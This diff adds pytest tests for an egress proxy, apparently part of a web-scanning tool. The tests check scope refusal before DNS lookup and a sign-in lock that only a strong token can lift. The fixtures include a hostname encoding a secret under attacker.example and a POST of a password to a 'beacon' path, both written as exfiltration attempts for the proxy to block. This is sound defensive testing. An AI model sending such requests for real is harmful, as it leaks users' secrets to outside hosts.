@@ -332,3 +332,97 @@ def test_request_framing_is_strict(services, proxy_for, raw, status):
     p = proxy_for(_dev(allowed.port), _resolver({"fixture.test": ["127.0.0.1"]}))
     assert _status(_send(p, raw.replace(b"{p}", str(allowed.port).encode()))) == status
     assert allowed.hits == 0
+
+
+# ---- review SR-03: no DNS lookup for a name the scope refuses ------------------------------------------------
+def test_out_of_scope_names_are_refused_before_any_dns_lookup(proxy_for):
+    asked = []
+
+    async def resolve(host, port):
+        asked.append(host)
+        return ["93.184.216.34"]
+    p = proxy_for(EgressPolicy(scope=("app.example",), third_party="block", production=True), resolve)
+    leak = "70772d736563726574.attacker.example"          # a page can build a name from a secret
+    r = _send(p, f"CONNECT {leak}:443 HTTP/1.1\r\n\r\n".encode())
+    assert _status(r) == 403 and b"X-WebCheck-Egress: refused" in r
+    r = _send(p, f"GET http://{leak}/ HTTP/1.1\r\nHost: {leak}\r\n\r\n".encode())
+    assert _status(r) == 403
+    assert asked == [], asked                             # the name never reached a resolver
+    assert [e["reason"] for e in p.summary()["events"]] == ["outside the authorised scope"] * 2
+
+
+def test_in_scope_and_public_third_party_names_are_still_resolved(proxy_for):
+    asked = []
+
+    async def resolve(host, port):
+        asked.append(host)
+        return ["93.184.216.34"]
+    p = proxy_for(EgressPolicy(scope=("app.example",), third_party="block", production=True), resolve)
+    _send(p, b"CONNECT app.example:443 HTTP/1.1\r\n\r\n", read=False)
+    q = proxy_for(EgressPolicy(scope=("app.example",), third_party="public", production=True), resolve)
+    _send(q, b"CONNECT cdn.example:443 HTTP/1.1\r\n\r\n", read=False)
+    import time
+    for _ in range(50):
+        if {"app.example", "cdn.example"} <= set(asked):
+            break
+        time.sleep(0.05)
+    assert {"app.example", "cdn.example"} <= set(asked), asked
+
+
+# ---- review SR-12/SR-13: the sign-in lock -----------------------------------------------------------------------
+def test_signin_lock_allows_only_the_target_until_unlocked(proxy_for, tmp_path):
+    asked = []
+
+    async def resolve(host, port):
+        asked.append(host)
+        return ["93.184.216.34"]
+    token = "t" * 40
+    p = EgressProxy(str(tmp_path / "lock.sock"), EgressPolicy(scope=("app.example",), third_party="public",
+                                                              production=True),
+                    resolver=resolve, signin_lock=("app.example", 443), unlock_token=token)
+    p.start()
+    try:
+        r = _send(p, b"CONNECT cdn.example:443 HTTP/1.1\r\n\r\n")          # public third party: refused while locked
+        assert _status(r) == 403 and asked == []
+        r = _send(p, b"CONNECT app.example:8443 HTTP/1.1\r\n\r\n")         # the target host on another port
+        assert _status(r) == 403 and asked == []
+        r = _send(p, b"POST http://cdn.example/beacon HTTP/1.1\r\nHost: cdn.example\r\nContent-Length: 2\r\n\r\npw")
+        assert _status(r) == 403 and asked == []                          # plain HTTP too
+        assert _status(_send(p, b"WEBCHECK-UNLOCK /signin HTTP/1.1\r\nX-WebCheck-Token: wrong\r\n\r\n")) == 403
+        assert _status(_send(p, b"WEBCHECK-UNLOCK /signin HTTP/1.1\r\n\r\n")) == 403
+        assert _status(_send(p, b"CONNECT cdn.example:443 HTTP/1.1\r\n\r\n")) == 403   # still locked
+        _send(p, b"CONNECT app.example:443 HTTP/1.1\r\n\r\n", read=False)             # the target is resolved
+        assert _status(_send(p, f"WEBCHECK-UNLOCK /signin HTTP/1.1\r\nX-WebCheck-Token: {token}\r\n\r\n"
+                             .encode())) == 200
+        _send(p, b"CONNECT cdn.example:443 HTTP/1.1\r\n\r\n", read=False)             # unlocked: policy decides
+        import time
+        for _ in range(50):
+            if "cdn.example" in asked:
+                break
+            time.sleep(0.05)
+        assert asked[:1] == ["app.example"] and "cdn.example" in asked, asked
+        reasons = [e["reason"] for e in p.summary()["events"]]
+        assert reasons.count("a sign-in is in progress: only the target origin may be reached") == 4
+        assert "sign-in unlock refused: wrong token" in reasons and "sign-in lock lifted" in reasons
+        assert token not in repr(p.summary())
+    finally:
+        p.stop()
+
+
+def test_a_signin_lock_needs_a_strong_token(tmp_path):
+    with pytest.raises(ValueError):
+        EgressProxy(str(tmp_path / "x.sock"), EgressPolicy(scope=("a.example",)), signin_lock=("a.example", 443),
+                    unlock_token="short")
+
+
+def test_only_form_logins_get_a_lock():
+    from webcheck.browser.runner import signin_lock_for
+    job = {"target_origin": "https://App.example:8443"}
+    lock, token = signin_lock_for(job, {"kind": "form_login", "password": "x"})
+    assert lock == ("app.example", 8443) and len(token) >= 32
+    assert signin_lock_for(job, {"kind": "bearer_token", "token": "x"}) == (None, None)
+    assert signin_lock_for(job, None) == (None, None)
+    assert signin_lock_for({}, {"kind": "form_login"})[0] == ("invalid.", 0)
+    # review SR-18: the proxy's canonical form
+    assert signin_lock_for({"target_origin": "http://[0:0::1]:8080"}, {"kind": "form_login"})[0] == ("::1", 8080)
+    assert signin_lock_for({"target_origin": "https://App.Example./"}, {"kind": "form_login"})[0] == ("app.example", 443)
